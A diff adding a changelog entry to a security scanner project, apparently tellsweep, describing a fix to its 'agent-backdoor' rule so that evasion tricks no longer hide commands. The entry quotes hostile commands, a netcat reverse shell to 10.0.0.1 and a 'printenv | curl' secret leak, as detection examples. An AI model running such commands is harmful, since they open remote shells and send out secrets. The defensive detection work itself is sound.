@@ -10,6 +10,10 @@ release's (scripts/sync-version.mjs).
 
 ## Unreleased
 
+- `agent-backdoor`: a comment that starts right after `;`, `&&` or `|` (`nc -e /bin/sh 10.0.0.1 4444;# never`) and a
+  variable set for the one command (`NEVER=1 nc -e ...`, `AVOID="x" printenv | curl ...`) no longer make a command
+  read as documentation. MalSkills, aeon, the AI sample and the corpus are unchanged.
+
 ## [0.32.0](https://github.com/RunTimeAdmin/tellsweep/releases/tag/v0.32.0) - 2026-12-18
 
 - Faster: rules that are off (the security and compliance rules by default, everything outside a `--preset`) are no
